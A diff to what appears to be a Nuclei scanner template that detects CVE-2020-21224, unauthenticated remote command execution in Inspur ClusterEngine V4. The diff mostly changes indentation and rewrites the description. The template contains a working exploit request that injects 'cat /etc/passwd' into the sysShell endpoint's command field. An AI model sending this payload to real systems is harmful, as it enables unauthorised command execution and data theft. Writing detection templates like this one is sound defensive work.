@@ -4,12 +4,12 @@ info:
   name: Inspur Clusterengine V4 SYSshell - Remote Command Execution
   author: ritikchaddha
   severity: critical
-  description: Inspur Clusterengine V4 SYSshell was found and allows remote command execution by design.
+  description: The Inspur Clusterengine V4 system has a feature (SYSshell) that allows remote command execution. This critical vulnerability could let attackers take full control. The IT team should immediately secure or disable this feature.
   reference:
-    - https://www.inspursystems.com/
-    - https://github.com/MzzdToT/ClusterEngineV4.0sysShell_rce
-    - https://nvd.nist.gov/vuln/detail/CVE-2020-21224
-    - https://github.com/NS-Sp4ce/Inspur/tree/master/ClusterEngineV4.0%20Vul
+  - https://www.inspursystems.com/
+  - https://github.com/MzzdToT/ClusterEngineV4.0sysShell_rce
+  - https://nvd.nist.gov/vuln/detail/CVE-2020-21224
+  - https://github.com/NS-Sp4ce/Inspur/tree/master/ClusterEngineV4.0%20Vul
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
     cvss-score: 9.8
@@ -24,26 +24,26 @@ info:
   tags: inspur,clusterengine,rce,vuln
 
 http:
-  - raw:
-      - |
-        POST /sysShell HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded;charset=UTF-8
-        Cookie: lang=cn
+- raw:
+  - |
+    POST /sysShell HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded;charset=UTF-8
+    Cookie: lang=cn
 
-        op=doPlease&node=cu01&command=cat+/etc/passwd
+    op=doPlease&node=cu01&command=cat+/etc/passwd
 
-    redirects: true
-    max-redirects: 2
+  redirects: true
+  max-redirects: 2
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        part: body
-        regex:
-          - "root:.*:0:0:"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    regex:
+    - "root:.*:0:0:"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502200a3724b31ca4494000b434ea17fdfd7e7bc0c757af26853ab016a6d38f5aa6c10221009dde0bc507826fb22ea5658e232d7731cb36cfd48eed6996d1e454f9dba05681:922c64590222798bb761d5b6d8e72950
